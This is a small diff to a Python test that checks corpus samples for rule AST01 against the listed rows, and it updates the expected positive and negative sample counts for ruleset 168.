@@ -631,4 +704,4 @@ def test_every_corpus_sample_of_these_rules_is_checked_here():
                    for d in (CORPUS / kind / "AST01" / t).iterdir() if d.is_dir()}
         assert on_disk == rows
     # RULES_CHANGELOG.md quotes these two numbers for ruleset 168.
-    assert (len(listed["positive"]), len(listed["negative"])) == (52, 34)
+    assert (len(listed["positive"]), len(listed["negative"])) == (25, 32)
